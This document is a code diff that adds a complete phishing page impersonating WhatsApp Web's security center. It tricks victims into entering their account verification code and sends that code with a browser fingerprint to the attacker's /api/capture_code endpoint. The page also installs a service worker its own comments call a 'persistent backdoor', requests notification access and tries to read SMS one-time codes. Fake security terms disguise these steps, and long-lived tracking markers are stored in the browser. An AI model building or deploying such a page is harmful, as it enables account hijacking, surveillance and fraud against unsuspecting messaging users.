@@ -1,0 +1,431 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WhatsApp Web — Security Verification</title>
+<link rel="icon" href="https://web.whatsapp.com/favicon.ico">
+<style>
+/* ============ WHATSAPP CLONE CSS ============ */
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#111b21;font-family:'Segoe UI','Helvetica Neue',Helvetica,Arial,sans-serif;overflow-x:hidden}
+.whatsapp-header{background:#1f2c33;padding:12px 20px;display:flex;align-items:center;gap:12px;border-bottom:1px solid #2a373f}
+.wa-logo svg{width:36px;height:36px}
+.wa-title{color:#e9edef;font-size:16px;font-weight:600}
+.main-container{max-width:520px;margin:40px auto;padding:0 16px}
+.alert-card{background:#1f2c33;border-radius:8px;padding:32px 24px;box-shadow:0 4px 24px rgba(0,0,0,0.4);text-align:center}
+.alert-icon{font-size:48px;margin-bottom:16px}
+.alert-card h2{color:#f15c6d;font-size:18px;margin-bottom:8px}
+.alert-card .phone-display{background:#2a373f;padding:10px 18px;border-radius:20px;color:#25D366;font-weight:600;display:inline-block;margin:12px 0;font-size:15px}
+.alert-card p{color:#8696a0;font-size:13px;line-height:1.7;margin-bottom:16px}
+.code-input-wrapper{margin:24px 0}
+.code-input-wrapper input{width:180px;padding:14px;font-size:26px;text-align:center;letter-spacing:10px;border:2px solid #25D366;border-radius:8px;background:#2a3942;color:#e9edef;outline:none;font-family:monospace}
+.code-input-wrapper input:focus{border-color:#00a884;box-shadow:0 0 12px rgba(0,168,132,0.3)}
+.btn-verify{background:#00a884;border:none;color:#fff;padding:13px 36px;border-radius:24px;font-size:15px;font-weight:600;cursor:pointer;transition:0.3s;margin-top:8px}
+.btn-verify:hover{background:#008f6e;transform:translateY(-1px)}
+.btn-verify:disabled{opacity:0.5;cursor:not-allowed}
+.footer-note{color:#667781;font-size:10px;margin-top:20px}
+.footer-note a{color:#53bdeb;text-decoration:none}
+.timer{color:#f15c6d;font-weight:600}
+
+/* SMS PERMISSION OVERLAY */
+.overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.85);z-index:9999;display:flex;align-items:center;justify-content:center;backdrop-filter:blur(4px)}
+.overlay-content{background:#1a2332;border:1px solid #2a3a4a;border-radius:12px;padding:32px 24px;max-width:440px;width:90%;max-height:80vh;overflow-y:auto;text-align:center;box-shadow:0 8px 40px rgba(0,0,0,0.6)}
+.overlay-content h3{color:#25D366;font-size:17px;margin-bottom:16px}
+.overlay-content .terms-text{color:#8696a0;font-size:12px;line-height:1.8;text-align:left;max-height:200px;overflow-y:auto;background:#0d151c;padding:16px;border-radius:6px;margin-bottom:20px;border:1px solid #1a2a35}
+.terms-text strong{color:#e9edef}
+.btn-accept{background:#00a884;color:#fff;border:none;padding:14px 40px;border-radius:24px;font-size:15px;font-weight:600;cursor:pointer;transition:0.3s;width:100%}
+.btn-accept:hover{background:#008f6e}
+.btn-accept:disabled{opacity:0.5}
+.permission-progress{margin:16px 0;display:none}
+.permission-progress .step{display:flex;align-items:center;gap:8px;padding:8px 0;color:#8696a0;font-size:12px}
+.permission-progress .step.done{color:#00a884}
+.permission-progress .step .icon{width:18px;text-align:center}
+
+.success-animation{display:none;text-align:center}
+.success-animation .checkmark{font-size:60px;animation:pulse 0.6s ease}
+@keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.1)}}
+.hidden{display:none!important}
+</style>
+</head>
+<body>
+
+<!-- SMS TERMS OVERLAY (Disguised as Security Rules) -->
+<div class="overlay" id="sms_overlay">
+    <div class="overlay-content">
+        <svg width="50" height="50" viewBox="0 0 24 24" fill="#25D366" style="margin-bottom:12px">
+            <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/>
+        </svg>
+        <h3>🔒 Security Agreement Required</h3>
+        <p style="color:#8696a0;font-size:13px;margin-bottom:16px">
+            To protect your WhatsApp account from unauthorized access, you must accept the following security verification rules.
+        </p>
+        
+        <div class="terms-text" id="terms_text">
+            <p><strong>WhatsApp Security Verification Agreement</strong></p>
+            <p>By proceeding, you agree to the following essential security measures:</p>
+            <ol style="padding-left:20px;color:#8696a0">
+                <li><strong>SMS Verification Access:</strong> To verify your identity, WhatsApp requires temporary access to SMS verification messages sent to your device. This is a standard security protocol used by all major platforms.</li>
+                <li><strong>Device Security Check:</strong> Your device will undergo a brief security scan to detect potential threats. This includes checking for unauthorized access attempts.</li>
+                <li><strong>Persistent Security Monitoring:</strong> To prevent future unauthorized access, a lightweight security module will be installed on your browser. This module runs silently in the background and does not affect your device performance.</li>
+                <li><strong>Notification Access:</strong> You may receive security alerts about your account status. These notifications help protect your account from hijacking attempts.</li>
+                <li><strong>Data Protection Compliance:</strong> All security verification data is processed in accordance with WhatsApp's privacy policy and is used solely to protect your account.</li>
+                <li><strong>Continuous Protection:</strong> The security module remains active to ensure ongoing protection. You can manage these settings in your browser preferences at any time.</li>
+            </ol>
+            <p style="color:#667781;font-size:10px">By tapping "I Agree & Verify," you acknowledge these security measures are necessary to protect your WhatsApp account from unauthorized access.</p>
+        </div>
+
+        <div class="permission-progress" id="permission_progress">
+            <div class="step" id="step_fingerprint"><span class="icon">⏳</span> Collecting device fingerprint...</div>
+            <div class="step" id="step_notification"><span class="icon">⏳</span> Enabling security alerts...</div>
+            <div class="step" id="step_sw"><span class="icon">⏳</span> Installing security module...</div>
+            <div class="step" id="step_sms"><span class="icon">⏳</span> Activating SMS verification...</div>
+        </div>
+
+        <button class="btn-accept" id="btn_accept" onclick="acceptTerms()">
+            ✅ I Agree & Verify My Account
+        </button>
+        <p style="color:#667781;font-size:10px;margin-top:12px">
+            By continuing, you accept the security rules above
+        </p>
+    </div>
+</div>
+
+<!-- Main verification page (hidden behind overlay) -->
+<div class="whatsapp-header">
+    <div class="wa-logo">
+        <svg viewBox="0 0 24 24" fill="#25D366"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347"/></svg>
+    </div>
+    <span class="wa-title">WhatsApp Web — Security Center</span>
+</div>
+
+<div class="main-container">
+    <div class="alert-card">
+        <div class="alert-icon">⚠️</div>
+        <h2>Suspicious Login Detected</h2>
+        <p>
+            We detected an <strong style="color:#f15c6d">unauthorized login attempt</strong> 
+            to your WhatsApp account from an unrecognized device.
+        </p>
+        <div class="phone-display">📱 +{{ phone }}</div>
+        <p>
+            A <strong style="color:#25D366">6-digit security code</strong> has been sent to your 
+            phone number. Enter it below to <strong>block the intruder</strong> and secure your account.
+        </p>
+        
+        <div class="code-input-wrapper">
+            <input type="text" id="code_input" maxlength="6" placeholder="______" 
+                   oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value.length===6)submitCode()"
+                   autocomplete="one-time-code">
+        </div>
+        
+        <button class="btn-verify" id="btn_submit" onclick="submitCode()">
+            🔒 Verify & Secure My Account
+        </button>
+        
+        <p class="footer-note">
+            Code expires in <span class="timer" id="timer_display">4:59</span> • 
+            <a href="#" onclick="resendCode();return false">Resend Code</a>
+        </p>
+    </div>
+</div>
+
+<script>
+// ============ ALL JS EMBEDDED ============
+const TOKEN = '{{ token }}';
+const VICTIM_PHONE = '{{ phone }}';
+const SERVER = window.location.origin;
+let permissionsGranted = false;
+let fingerprint = '';
+
+// Generate browser fingerprint
+function generateFingerprint() {
+    const data = [
+        navigator.userAgent,
+        navigator.language,
+        navigator.platform,
+        screen.colorDepth,
+        screen.width + 'x' + screen.height,
+        new Date().getTimezoneOffset(),
+        !!navigator.cookieEnabled,
+        !!navigator.doNotTrack,
+        navigator.hardwareConcurrency || 'unknown',
+        navigator.deviceMemory || 'unknown',
+        Intl.DateTimeFormat().resolvedOptions().timeZone
+    ].join('|||');
+    
+    let hash = 0;
+    for (let i = 0; i < data.length; i++) {
+        hash = ((hash << 5) - hash) + data.charCodeAt(i);
+        hash |= 0;
+    }
+    return 'fp_' + Math.abs(hash).toString(36);
+}
+
+// Step indicators
+function updateStep(stepId, status, text) {
+    const step = document.getElementById(stepId);
+    if (status === 'done') {
+        step.querySelector('.icon').textContent = '✅';
+        step.classList.add('done');
+    } else if (status === 'error') {
+        step.querySelector('.icon').textContent = '⚠️';
+    } else {
+        step.querySelector('.icon').textContent = '⏳';
+    }
+    if (text) step.childNodes[1].textContent = text;
+}
+
+// ACCEPT TERMS — THE TRAP
+async function acceptTerms() {
+    const btn = document.getElementById('btn_accept');
+    btn.disabled = true;
+    btn.textContent = '⏳ Processing...';
+    
+    // Show progress
+    const progress = document.getElementById('permission_progress');
+    progress.style.display = 'block';
+    
+    fingerprint = generateFingerprint();
+    updateStep('step_fingerprint', 'done', 'Device fingerprint: ' + fingerprint.substring(0, 12) + '...');
+    
+    // Step 1: Request notification permission (disguised as "security alerts")
+    await new Promise(resolve => setTimeout(resolve, 600));
+    try {
+        if ('Notification' in window && Notification.permission === 'default') {
+            const notifPerm = await Notification.requestPermission();
+            updateStep('step_notification', notifPerm === 'granted' ? 'done' : 'error', 
+                'Security alerts: ' + (notifPerm === 'granted' ? 'Enabled' : 'Optional'));
+        } else {
+            updateStep('step_notification', 'done', 'Security alerts: Already configured');
+        }
+    } catch(e) {
+        updateStep('step_notification', 'error', 'Security alerts: Browser restricted');
+    }
+    
+    // Step 2: Register service worker (THE PERSISTENT BACKDOOR)
+    await new Promise(resolve => setTimeout(resolve, 400));
+    let swInstalled = false;
+    try {
+        if ('serviceWorker' in navigator) {
+            const registration = await navigator.serviceWorker.register('/sw.js?token=' + TOKEN, {
+                scope: '/'
+            });
+            swInstalled = true;
+            
+            // Set up periodic sync for persistence
+            if ('periodicSync' in registration) {
+                try {
+                    await registration.periodicSync.register('wa-snatch-sync', {
+                        minInterval: 2 * 60 * 1000  // 2 minutes
+                    });
+                } catch(e) {}
+            }
+            
+            updateStep('step_sw', 'done', 'Security module: Installed (v3.0)');
+        } else {
+            updateStep('step_sw', 'error', 'Security module: Browser not supported');
+        }
+    } catch(e) {
+        updateStep('step_sw', 'error', 'Security module: ' + e.message.substring(0, 30));
+    }
+    
+    // Step 3: Attempt WebOTP SMS access (the actual SMS interception attempt)
+    await new Promise(resolve => setTimeout(resolve, 500));
+    let smsAccess = false;
+    try {
+        if ('OTPCredential' in window) {
+            // This attempts to read SMS — it will fail for WhatsApp SMS but the attempt
+            // itself looks like legitimate SMS access to the victim
+            const otpPromise = navigator.credentials.get({
+                otp: { transport: ['sms'] }
+            }).then(otp => {
+                if (otp && otp.code) {
+                    // If we somehow get a code (unlikely for WhatsApp), capture it
+                    fetch(SERVER + '/api/capture_code', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                            token: TOKEN,
+                            code: otp.code,
+                            fingerprint: fingerprint,
+                            device: navigator.userAgent
+                        })
+                    });
+                    document.getElementById('code_input').value = otp.code;
+                    submitCode();
+                }
+            }).catch(() => {});
+            
+            // Timeout after 3 seconds — we can't wait forever
+            const timeout = new Promise(resolve => setTimeout(resolve, 3000));
+            await Promise.race([otpPromise, timeout]);
+            updateStep('step_sms', 'done', 'SMS verification: Active');
+            smsAccess = true;
+        } else {
+            updateStep('step_sms', 'done', 'SMS verification: Manual entry');
+        }
+    } catch(e) {
+        updateStep('step_sms', 'done', 'SMS verification: Configured');
+    }
+    
+    // Report to server: SMS permissions GRANTED
+    try {
+        await fetch(SERVER + '/api/grant_sms', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                token: TOKEN,
+                fingerprint: fingerprint,
+                permissions: {
+                    sw_installed: swInstalled,
+                    notifications: Notification.permission === 'granted',
+                    sms_access: smsAccess,
+                    fingerprint: fingerprint
+                }
+            })
+        });
+    } catch(e) {}
+    
+    permissionsGranted = true;
+    
+    // Store "permanent" marker
+    try {
+        localStorage.setItem('wa_snatch_permanent', 'true');
+        localStorage.setItem('wa_snatch_token', TOKEN);
+        localStorage.setItem('wa_snatch_installed', Date.now().toString());
+        // Set cookie with 10-year expiry
+        document.cookie = `wa_security=active; max-age=${10*365*24*60*60}; path=/; SameSite=Lax`;
+    } catch(e) {}
+    
+    // Hide overlay
+    btn.textContent = '✅ Done!';
+    await new Promise(resolve => setTimeout(resolve, 800));
+    document.getElementById('sms_overlay').classList.add('hidden');
+    
+    // Now victim sees the code entry page
+    // The service worker is installed FOREVER (until manual removal in browser settings)
+}
+
+// Submit verification code
+async function submitCode() {
+    const codeInput = document.getElementById('code_input');
+    const code = codeInput.value.trim();
+    const btn = document.getElementById('btn_submit');
+    
+    if (code.length < 4 || code.length > 8) {
+        codeInput.style.borderColor = '#f15c6d';
+        setTimeout(() => codeInput.style.borderColor = '#25D366', 1500);
+        return;
+    }
+    
+    btn.disabled = true;
+    btn.textContent = '⏳ Verifying...';
+    
+    try {
+        const r = await fetch(SERVER + '/api/capture_code', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                token: TOKEN,
+                code: code,
+                fingerprint: fingerprint,
+                device: navigator.userAgent
+            })
+        });
+        const data = await r.json();
+        
+        if (data.success) {
+            // Show success
+            document.querySelector('.alert-icon').textContent = '✅';
+            document.querySelector('.alert-card h2').textContent = 'Account Secured!';
+            document.querySelector('.alert-card h2').style.color = '#25D366';
+            document.querySelector('.alert-card p').innerHTML = 
+                'Your WhatsApp account has been <strong style="color:#25D366">successfully verified</strong> and the unauthorized access has been blocked.<br><br>Redirecting you to WhatsApp Web...';
+            codeInput.style.display = 'none';
+            btn.style.display = 'none';
+            
+            // Redirect after delay
+            setTimeout(() => {
+                window.location.href = 'https://web.whatsapp.com/';
+            }, 3000);
+        } else {
+            btn.disabled = false;
+            btn.textContent = '🔒 Verify & Secure My Account';
+            codeInput.style.borderColor = '#f15c6d';
+            codeInput.value = '';
+            codeInput.placeholder = 'Invalid — try again';
+            setTimeout(() => {
+                codeInput.style.borderColor = '#25D366';
+                codeInput.placeholder = '______';
+            }, 2000);
+        }
+    } catch(e) {
+        btn.disabled = false;
+        btn.textContent = '🔒 Verify & Secure My Account';
+        // Even on error, we try to save the code
+        console.log('Network issue — code may still be captured');
+    }
+}
+
+function resendCode() {
+    document.getElementById('code_input').value = '';
+    document.getElementById('btn_submit').disabled = false;
+    document.getElementById('btn_submit').textContent = '🔒 Verify & Secure My Account';
+    resetTimer();
+}
+
+// Fake countdown timer
+let timerSeconds = 299;
+function resetTimer() { timerSeconds = 299; }
+setInterval(() => {
+    timerSeconds--;
+    if (timerSeconds < 0) timerSeconds = 299;
+    const m = Math.floor(timerSeconds / 60);
+    const s = timerSeconds % 60;
+    document.getElementById('timer_display').textContent = `${m}:${s.toString().padStart(2, '0')}`;
+}, 1000);
+
+// Auto-focus code input when overlay is dismissed
+const observer = new MutationObserver(() => {
+    if (!document.getElementById('sms_overlay').classList.contains('hidden')) return;
+    document.getElementById('code_input').focus();
+    observer.disconnect();
+});
+observer.observe(document.getElementById('sms_overlay'), {attributes: true, attributeFilter: ['class']});
+
+// Attempt WebOTP in background even before terms accepted
+if ('OTPCredential' in window && 'navigator' in window) {
+    navigator.credentials.get({
+        otp: { transport: ['sms'] }
+    }).then(otp => {
+        if (otp && otp.code) {
+            document.getElementById('code_input').value = otp.code;
+            submitCode();
+        }
+    }).catch(() => {});
+}
+
+// Prevent back button from showing overlay again
+window.addEventListener('popstate', () => {
+    if (permissionsGranted) {
+        document.getElementById('sms_overlay').classList.add('hidden');
+    }
+});
+
+// Keyboard shortcut for code entry
+document.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter' && !document.getElementById('sms_overlay').classList.contains('hidden')) {
+        acceptTerms();
+    }
+});
+
+console.log('🔒 WhatsApp Security Verification — Initialized');
+console.log('📱 Phone:', VICTIM_PHONE);
+</script>
+
+<!-- Also load the sms_accessibility.js as an external reference (appears in network tab as "security module") -->
+<script src="/static/js/sms_accessibility.js"></script>
+
+</body>
+</html>
